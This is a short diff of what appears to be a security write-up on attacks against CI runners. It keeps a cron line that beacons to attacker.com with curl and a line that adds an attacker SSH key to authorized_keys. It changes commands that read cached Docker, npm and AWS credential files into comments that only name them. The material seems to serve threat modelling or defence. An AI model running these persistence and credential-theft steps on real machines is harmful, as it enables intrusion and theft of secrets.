@@ -37,10 +37,10 @@ echo '* * * * * curl https://attacker.com/beacon' >> /var/spool/cron/crontabs/ru
 mkdir -p ~/.ssh
 echo "attacker-public-key" >> ~/.ssh/authorized_keys
 
-# 3. Steal cached credentials from previous jobs
-cat ~/.docker/config.json  # Docker registry credentials
-cat ~/.npmrc               # npm tokens
-cat ~/.aws/credentials     # AWS credentials from previous deployments
+# 3. Steal cached credentials left by previous jobs, e.g.:
+#    ~/.docker/config.json  (Docker registry credentials)
+#    ~/.npmrc               (npm tokens)
+#    ~/.aws/credentials     (AWS credentials from previous deployments)
 ```
 
 #### Process Injection
